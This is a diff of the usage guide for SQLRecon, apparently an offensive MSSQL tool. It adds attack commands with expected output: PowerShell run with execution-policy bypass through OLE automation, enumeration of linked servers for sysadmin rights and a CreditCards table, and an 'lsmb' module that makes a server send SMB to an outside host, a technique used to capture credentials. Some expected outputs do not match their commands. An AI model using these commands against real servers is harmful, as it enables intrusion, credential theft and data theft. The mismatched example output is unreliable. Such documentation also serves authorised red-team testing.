@@ -164,7 +164,7 @@ Expected output:
 
 **olecmd**
 
-`SQLRecon.exe -a local -s sql02 -d master -u sa -p Password123 -m olecmd -o notepad.exe`
+`SQLRecon.exe -a local -s sql02 -d master -u sa -p Password123 -m olecmd -o "powershell -exec bypass -nop echo 1 > c:\temp\ole.txt"`
 
 Expected output:
 ```
@@ -179,7 +179,7 @@ Expected output:
 
 Expected output:
 ```
-SQLRecon.exe -a local -s sql02 -d master -u sa -p Password123 -m olecmd -o notepad.exe
+SQLRecon.exe -a local -s sql02 -d master -u sa -p Password123 -m olecmd -o "powershell -exec bypass -nop echo 1 > c:\temp\ole.txt"
 
 [+] Executing notepad.exe on sql02
 
@@ -312,7 +312,6 @@ Expected output:
 ```
 
 ## Using Linked SQL Server Modules
-
 **lquery**
 
 `SQLRecon.exe -a local -s sql01 -d master -u sa -p Password123 -m lquery -l SQL02 -o "SELECT @@SERVERNAME;"`
@@ -322,4 +321,62 @@ Expected output:
 [+] Executing SELECT @@SERVERNAME; on SQL02 via sql01
 
 SQL02
+```
+
+**lwhoami**
+`SQLRecon.exe -a windows -s sql01 -d master -m lwhoami -l SQL02`
+
+Expected output:
+```
+[+] Executing 'SELECT SYSTEM_USER' on SQL02 via sql01
+
+[+] Logged in as:
+
+sa
+```
+**lroles**
+`SQLRecon.exe -a windows -s sql01 -d master -m lroles -l SQL02`
+
+Expected output:
+```
+[+] Enumerating roles on SQL02 via sql01
+
+[+] User is a member of public role
+[+] User is a member of sysadmin role
+```
+
+**ldatabases**
+`SQLRecon.exe -a windows -s sql01 -d master -m ldatabases -l SQL02`
+
+Expected output:
+```
+[+] Databases on SQL02 via sql01
+
+name |
+-------
+master |
+tempdb |
+model |
+msdb |
+SuperSecretDB |
+```
+
+**ltables**
+`SQLRecon.exe -a windows -s sql01 -d master -m ltables -o SuperSecretDB -l SQL02`
+
+Expected output:
+```
+[+] Tables in database master on SQL02 via sql01
+
+TABLE_CATALOG | TABLE_SCHEMA | TABLE_NAME | TABLE_TYPE |
+---------------------------------------------------------
+SuperSecretDB | dbo | CreditCards | BASE TABLE |
+```
+
+**lsmb**
+`SQLRecon.exe -a windows -s sql01 -d master -m lsmb -o \\192.168.0.48\test -l SQL02`
+
+Expected output:
+```
+[+] Sending SMB Request from SQL02 to \\192.168.0.48\test via sql01
 ```
